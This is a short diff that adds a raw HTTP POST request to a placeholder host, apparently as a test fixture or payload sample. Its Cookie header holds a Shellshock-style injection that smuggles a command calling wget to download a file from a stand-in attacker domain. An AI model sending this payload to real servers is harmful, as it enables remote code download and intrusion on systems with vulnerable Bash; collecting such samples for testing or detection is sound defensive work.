@@ -1,0 +1,5 @@
+POST /api/x HTTP/1.1
+Host: demo.example.com
+Cookie: () { :;}; wget http://evil.tld/x
+Connection: close
+
